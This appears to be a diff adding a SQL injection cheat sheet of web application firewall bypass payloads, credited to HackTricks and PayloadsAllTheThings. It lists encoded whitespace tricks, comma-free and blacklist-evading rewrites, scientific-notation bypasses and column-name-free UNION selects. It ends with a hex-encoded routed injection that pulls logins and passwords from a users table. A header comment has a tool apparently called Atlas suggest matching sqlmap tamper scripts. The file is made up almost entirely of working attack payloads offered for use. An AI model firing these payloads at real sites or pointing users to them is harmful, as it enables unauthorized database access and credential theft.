@@ -1,0 +1,38 @@
+# SQLi WAF bypasses. Source: HackTricks / PayloadsAllTheThings. Let Atlas (~/Atlas on VPS) suggest
+# matching sqlmap --tamper scripts.
+
+## No spaces (%20) — whitespace alternatives
+?id=1%09and%091=1%09--          # tab
+?id=1%0Dand%0D1=1%0D--          # CR
+?id=1%0Cand%0C1=1%0C--
+?id=1%0Band%0B1=1%0B--
+?id=1%0Aand%0A1=1%0A--          # LF
+?id=1%A0and%A01=1%A0--
+?id=1/*comment*/and/**/1=1/**/--   # comments as separators
+?id=(1)and(1)=(1)--                # parentheses
+
+## No commas
+LIMIT 0,1          -> LIMIT 1 OFFSET 0
+SUBSTR('SQL',1,1)  -> SUBSTR('SQL' FROM 1 FOR 1)
+SELECT 1,2,3,4     -> UNION SELECT * FROM (SELECT 1)a JOIN (SELECT 2)b JOIN (SELECT 3)c JOIN (SELECT 4)d
+
+## Keyword blacklist — case + equivalent operators
+AnD / aNd          # case toggling
+AND  -> && -> %26%26
+OR   -> || -> %7C%7C
+=    -> LIKE , REGEXP , RLIKE   (or: not < and not >)
+> X  -> not between 0 and X
+WHERE -> HAVING    (-> LIMIT X,1 -> group_concat(CASE(table_schema)When(database())Then(table_name)END))
+
+## Scientific notation (GoSecure / AWS WAF bypass)
+-1' or 1.e(1) or '1'='1
+-1' or 1337.1337e1 or '1'='1
+' or 1.e('')=
+
+## Column-name restriction bypass
+0 UNION SELECT * FROM flag                                   # same column count -> just select *
+-1 UNION SELECT 0,0,0, F.3 FROM (SELECT 1,2,3 UNION SELECT * FROM demo)F;   # read col 3 without its name
+
+## Routed SQLi (hex-encode a nested query so the injectable query feeds the output query)
+-1' union select 0x2d312720756e696f6e2073656c656374206c6f67696e2c70617373776f72642066726f6d2075736572732d2d2061 -- a
+# = hex of:  -1' union select login,password from users-- a
